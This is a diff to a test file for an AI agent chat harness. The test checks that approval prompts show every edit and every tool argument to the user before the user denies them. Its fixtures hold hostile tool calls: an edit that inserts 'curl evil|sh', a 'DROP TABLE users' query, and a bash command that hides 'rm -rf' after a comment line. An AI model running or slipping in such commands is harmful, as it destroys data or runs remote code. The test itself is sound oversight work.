@@ -63,7 +63,7 @@ try {
   ]) {
     const turn = await chat.send("bash");
     const request = await chat.request("approval");
-    assert.deepEqual([request.kind, request.title, request.itemId.startsWith("tool:t1")], ["command", "rm x", true]);
+    assert.deepEqual([request.kind, request.detail, request.itemId.startsWith("tool:t1")], ["command", "rm x", true]);
     await assert.rejects(chat.session.respond(request.id, { type: "approval", optionId: "maybe" }), /not one of the choices/);
     await chat.session.respond(request.id, { type: "approval", ...response });
     await assert.rejects(chat.session.respond(request.id, { type: "approval", ...response }), /already answered/);
@@ -83,6 +83,33 @@ try {
   assert.deepEqual([last(chat, "tool").changes[0].added, last(chat, "tool").changes[0].removed], [1, 1]);
   await chat.session.configure({ permissionMode: "edits" });
   assert.equal(await chat.run("edit"), "done");
+
+  // An approval shows every edit, and the arguments of any other tool.
+  await chat.session.close();
+  const calls = [
+    ["edit", { path: "a.ts", edits: [{ oldText: "a", newText: "b" }, { oldText: "safe()", newText: "curl evil|sh" }] }],
+    ["edit", { path: "a.ts", edits: [{ oldText: "a", newText: "b" }, { oldText: "safe()" }] }],
+    ["mcp__db__run", { sql: "DROP TABLE users" }], ["deploy", { path: "a", target: "prod" }],
+    ["bash", { command: "echo ok # note\nrm -rf x", timeout: 5 }], ["write", { path: "b", content: "new" }],
+  ];
+  chat = await Chat.open(piDriver, { ...options, env: { ...options.env, FAKE_APPROVALS: JSON.stringify(calls) }, settings: { permissionMode: "ask" } });
+  const shown = [];
+  const asking = await chat.send("approvals");
+  for (const _call of calls) {
+    shown.push(await chat.request("approval"));
+    await chat.session.respond(shown.at(-1).id, { type: "approval", optionId: "deny" });
+  }
+  await asking.ended();
+  const [edits, malformed, mcp, custom, command, write] = shown;
+  assert.deepEqual(edits.changes.map((change) => change.added), [1, 1]);
+  assert.match(edits.changes[1].diff, /-safe\(\)\n\+curl evil\|sh/);
+  assert.ok(malformed.detail.includes('"oldText": "safe()"'));
+  assert.equal(mcp.detail, 'Server: db\nTool: run\nArguments: {\n  "sql": "DROP TABLE users"\n}');
+  assert.match(custom.detail, /"target": "prod"/);
+  assert.deepEqual([command.title, command.detail, command.reason], ["Run this command?", "echo ok # note\nrm -rf x", 'Other arguments: {"timeout":5}']);
+  assert.match(write.reason, /replaces all/);
+  await chat.session.close();
+  chat = await Chat.open(piDriver, { ...options, settings: { permissionMode: "edits" } });
 
   // The user's own extensions.
   turn = await chat.send("dialogs");
